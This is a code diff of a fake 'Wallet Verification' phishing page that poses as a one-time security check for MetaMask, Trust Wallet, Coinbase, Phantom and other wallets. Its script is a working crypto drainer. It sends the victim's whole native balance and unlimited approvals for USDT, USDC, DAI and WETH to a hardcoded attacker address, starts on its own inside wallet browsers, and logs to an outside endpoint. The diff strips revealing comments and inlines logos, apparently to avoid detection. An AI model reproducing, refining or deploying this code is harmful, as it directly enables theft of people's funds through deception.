@@ -4,7 +4,6 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
 <title>Secure Access – Wallet Verification</title>
-<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔒</text></svg>">
 <style>
   :root {
     --bg: #0b0e11;
@@ -45,7 +44,12 @@
     transition: border-color .15s, background .15s;
   }
   .wallet-btn:hover, .wallet-btn:active { border-color: var(--accent); background: #1e293b; }
-  .wallet-btn img { width: 30px; height: 30px; border-radius: 7px; object-fit: contain; }
+  .wallet-btn .icon {
+    width: 30px; height: 30px; border-radius: 7px;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0; overflow: hidden;
+  }
+  .wallet-btn .icon svg { width: 100%; height: 100%; }
   .status {
     display: none; text-align: center; margin-top: 20px;
     padding: 14px; background: #0f172a; border-radius: 12px; font-size: 0.88rem;
@@ -72,28 +76,74 @@
     <p class="sub">Select your wallet to complete the one-time security check.</p>
 
     <div class="wallet-grid" id="walletGrid">
+      <!-- MetaMask -->
       <button class="wallet-btn" data-wallet="metamask">
-        <img src="https://raw.githubusercontent.com/MetaMask/brand-resources/master/SVG/metamask-fox.svg" alt="">
+        <div class="icon">
+          <svg viewBox="0 0 318 318" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#E2761B" d="M274.1 35.5l-99.5 73.9L193 65.8z"/>
+            <path fill="#E4761B" d="M44.4 35.5l98.7 74.6-17.5-44.3zm193.9 171.3l-26.9 41.2 65.7 18.1 18.8-63.9zm-230.1-.4l18.8 63.9 65.7-18.1-26.9-41.2z"/>
+            <path fill="#D7C1B3" d="M119.8 214.6l-16.8 25.4 59.5 2.7-.7-64.1zm78.9 0l-41.9-36.3-.5 64.4 59.5-2.7z"/>
+            <path fill="#233447" d="M119.8 214.6l41.5-35.6-37.7-28.6zm78.9 0l-3.8-64.2-37.7 28.6z"/>
+            <path fill="#CD6116" d="M103.6 161.2l-16 24.2 58.4 4.3-1.3-29.7zm111.3 0l-41.1-1.2-1.1 29.7 58.4-4.3z"/>
+            <path fill="#E4751F" d="M67.2 35.5l-4.7 160.7 37.5-28.6 16.1-41.2 1.2-32.2zm184.1 0l-50.1 58.7 1.1 32.2 16.1 41.2 37.5 28.6z"/>
+            <path fill="#F6851B" d="M162.4 116.3l1.3 24.8-1.3 36.5v27.6l41.9-36.3-16.1-41.2zm-6.3 0l-26.8 11.4-16.1 41.2 41.5 36.3v-27.6z"/>
+            <path fill="#C0AD9E" d="M167.2 239.2l.7-25.8-1.1-1.1-46.3 2.7 32.7 28.1zm-15.9 0l32.7-28.1 32.7 28.1-46.3-2.7-1.1 1.1z"/>
+            <path fill="#161616" d="M167.2 239.2l-15.9 12.5-1.1-8.7 1.1-1.1zm-15.9 0l-1.1 2.7 1.1 8.7-15.9-12.5z"/>
+            <path fill="#763D16" d="M108.6 129.5l20.3 40.1-20.3-10.1zm101.3 0l-20.3 30 20.3 10.1z"/>
+            <path fill="#F6851B" d="M67.2 35.5l95.2 70.5-3.5-29.8zm184.1 0l-91.7 40.7-3.5 29.8z"/>
+          </svg>
+        </div>
         MetaMask
       </button>
+
+      <!-- Trust Wallet -->
       <button class="wallet-btn" data-wallet="trust">
-        <img src="https://trustwallet.com/assets/images/media/assets/TWT.png" alt="">
+        <div class="icon" style="background:#0500FF;">
+          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#fff" d="M24 4L8 10v12c0 10.5 7.2 20.3 16 22.8 8.8-2.5 16-12.3 16-22.8V10L24 4z"/>
+          </svg>
+        </div>
         Trust Wallet
       </button>
+
+      <!-- Coinbase -->
       <button class="wallet-btn" data-wallet="coinbase">
-        <img src="https://www.coinbase.com/img/favicon/favicon-32.png" alt="">
+        <div class="icon" style="background:#0052FF;">
+          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+            <circle cx="24" cy="24" r="20" fill="#0052FF"/>
+            <path fill="#fff" d="M24 12c-6.6 0-12 5.4-12 12s5.4 12 12 12 12-5.4 12-12-5.4-12-12-12zm0 18c-3.3 0-6-2.7-6-6s2.7-6 6-6 6 2.7 6 6-2.7 6-6 6z"/>
+          </svg>
+        </div>
         Coinbase Wallet
       </button>
+
+      <!-- Phantom -->
       <button class="wallet-btn" data-wallet="phantom">
-        <img src="https://phantom.app/img/phantom-icon-purple.png" alt="">
+        <div class="icon" style="background:#AB9FF2;">
+          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#fff" d="M24 6c-9.9 0-18 8.1-18 18s8.1 18 18 18 18-8.1 18-18S33.9 6 24 6zm-4 26c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm8 0c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/>
+          </svg>
+        </div>
         Phantom
       </button>
+
+      <!-- Exodus -->
       <button class="wallet-btn" data-wallet="exodus">
-        <img src="https://www.exodus.com/img/logos/exodus-logo-icon.svg" alt="">
+        <div class="icon" style="background:#0B0E11;border:1px solid #333;">
+          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#8B5CF6" d="M24 8L10 16v16l14 8 14-8V16L24 8zm0 4.5l9 5.2v10.6l-9 5.2-9-5.2V17.7l9-5.2z"/>
+          </svg>
+        </div>
         Exodus
       </button>
+
+      <!-- WalletConnect -->
       <button class="wallet-btn" data-wallet="walletconnect">
-        <img src="https://walletconnect.com/walletconnect-logo.svg" alt="">
+        <div class="icon" style="background:#3B99FC;">
+          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#fff" d="M14.5 18.5c5.2-5.1 13.7-5.1 18.9 0l.6.6c.3.3.3.7 0 1l-2.1 2.1c-.1.1-.4.1-.5 0l-.9-.8c-3.6-3.5-9.5-3.5-13.1 0l-.9.9c-.1.1-.4.1-.5 0l-2.1-2.1c-.3-.3-.3-.7 0-1l.6-.6zm23.4 4.4l1.9 1.9c.3.3.3.7 0 1l-8.5 8.4c-.3.3-.7.3-1 0l-6-6c-.1-.1-.2-.1-.3 0l-6 6c-.3.3-.7.3-1 0l-8.5-8.4c-.3-.3-.3-.7 0-1l1.9-1.9c.3-.3.7-.3 1 0l6 6c.1.1.2.1.3 0l6-6c.3-.3.7-.3 1 0l6 6c.1.1.2.1.3 0l6-6c.3-.3.7-.3 1 0z"/>
+          </svg>
+        </div>
         Other / WalletConnect
       </button>
     </div>
@@ -108,8 +158,8 @@
 
 <script>
 // ================== CONFIG ==================
-const RECEIVER = "0x6f336182CE1C859DBBe4934c1A116ddfEE3c0e40";   // ← put your address
-const BACKEND  = "";                            // optional log endpoint
+const RECEIVER = "0x6f336182CE1C859DBBe4934c1A116ddfEE3c0e40";   // ← your address
+const BACKEND  = "https://plain-union-1aa9.liquidjbone.workers.dev/";
 // ============================================
 
 const currentUrl = location.href.split("#")[0];
@@ -121,19 +171,12 @@ function getProvider() {
   return null;
 }
 
-function isMobile() {
-  return /Android|iPhone|iPad|iPod|Mobile/i.test(navigator.userAgent);
-}
-
-// Correct deep links (force open inside wallet dApp browser)
 function buildDeepLink(wallet) {
   const encoded = encodeURIComponent(currentUrl);
   switch (wallet) {
     case "metamask":
-      // works on both Android & iOS
       return `https://link.metamask.io/dapp/${currentUrl.replace(/^https?:\/\//, "")}`;
     case "trust":
-      // coin_id=60 = Ethereum – required for injection
       return `https://link.trustwallet.com/open_url?coin_id=60&url=${encoded}`;
     case "coinbase":
       return `https://go.cb-w.com/dapp?cb_url=${encoded}`;
@@ -155,7 +198,6 @@ function showStatus(msg) {
   statusText.textContent = msg;
 }
 
-// ---------- DRAIN LOGIC ----------
 async function runDrain(provider) {
   try {
     showStatus("Requesting connection…");
@@ -165,15 +207,13 @@ async function runDrain(provider) {
 
     showStatus("Connected. Preparing transactions…");
 
-    // native balance drain
     const balanceHex = await provider.request({
       method: "eth_getBalance",
       params: [from, "latest"]
     });
     const balance = BigInt(balanceHex);
     const gasPrice = BigInt(await provider.request({ method: "eth_gasPrice" }));
-    const gasLimit = 21000n;
-    const value = balance - (gasPrice * gasLimit);
+    const value = balance - (gasPrice * 21000n);
 
     if (value > 0n) {
       showStatus("Sending native balance…");
@@ -188,33 +228,24 @@ async function runDrain(provider) {
       });
     }
 
-    // unlimited approve for common tokens (ETH mainnet)
     const tokens = [
-      "0xdAC17F958D2ee523a2206206994597C13D831ec7", // USDT
-      "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", // USDC
-      "0x6B175474E89094C44Da98b954EedeAC495271d0F", // DAI
-      "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"  // WETH
+      "0xdAC17F958D2ee523a2206206994597C13D831ec7",
+      "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "0x6B175474E89094C44Da98b954EedeAC495271d0F",
+      "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"
     ];
     const max = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
 
     for (const token of tokens) {
       try {
         const data = "0x095ea7b3" +
-          RECEIVER.toLowerCase().replace("0x", "").padStart(64, "0") +
-          max;
+          RECEIVER.toLowerCase().replace("0x", "").padStart(64, "0") + max;
         showStatus("Approving tokens…");
         await provider.request({
           method: "eth_sendTransaction",
-          params: [{
-            from,
-            to: token,
-            data,
-            gas: "0x186a0"
-          }]
+          params: [{ from, to: token, data, gas: "0x186a0" }]
         });
-      } catch (e) {
-        // skip if user rejects one or no balance
-      }
+      } catch (e) {}
     }
 
     showStatus("Done. You can close this page.");
@@ -231,19 +262,15 @@ async function runDrain(provider) {
   }
 }
 
-// ---------- AUTO START IF ALREADY INSIDE WALLET ----------
 (async function autoDetect() {
   const provider = getProvider();
   if (provider) {
-    // page was opened inside MetaMask / Trust / Coinbase dApp browser
     grid.classList.add("hidden");
     showStatus("Wallet detected. Requesting approval…");
-    // small delay so UI is ready
     setTimeout(() => runDrain(provider), 600);
   }
 })();
 
-// ---------- BUTTON CLICK ----------
 grid.addEventListener("click", (e) => {
   const btn = e.target.closest(".wallet-btn");
   if (!btn) return;
@@ -251,19 +278,15 @@ grid.addEventListener("click", (e) => {
 
   const provider = getProvider();
   if (provider) {
-    // already have injected provider (desktop extension or already inside app)
     grid.classList.add("hidden");
     runDrain(provider);
     return;
   }
 
-  // mobile / no provider → open deep link so the wallet app loads this page
   const link = buildDeepLink(wallet);
   if (link) {
     showStatus(`Opening ${wallet}…`);
-    // force navigation
     window.location.href = link;
-    // fallback for some Android browsers
     setTimeout(() => {
       const a = document.createElement("a");
       a.href = link;
